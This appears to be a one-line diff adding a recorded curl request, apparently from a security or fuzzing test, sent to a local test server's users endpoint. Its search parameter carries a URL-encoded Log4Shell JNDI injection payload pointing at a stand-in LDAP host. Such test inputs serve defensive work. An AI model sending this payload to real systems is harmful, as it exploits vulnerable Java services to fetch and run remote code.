@@ -1,0 +1,1 @@
+curl -X GET 'http://127.0.0.1:46793/users?search=%24%7Bjndi%3Aldap%3A%2F%2Fx.test%2Fa%7D' -H 'accept-encoding: gzip, deflate' -H 'connection: keep-alive' -H 'user-agent: python-httpx/0.29.0' -H 'accept: application/json' -H 'x-request-id: 3174c31efa9242be9c74f80034de4865' -H 'authorization: ***MASKED***'
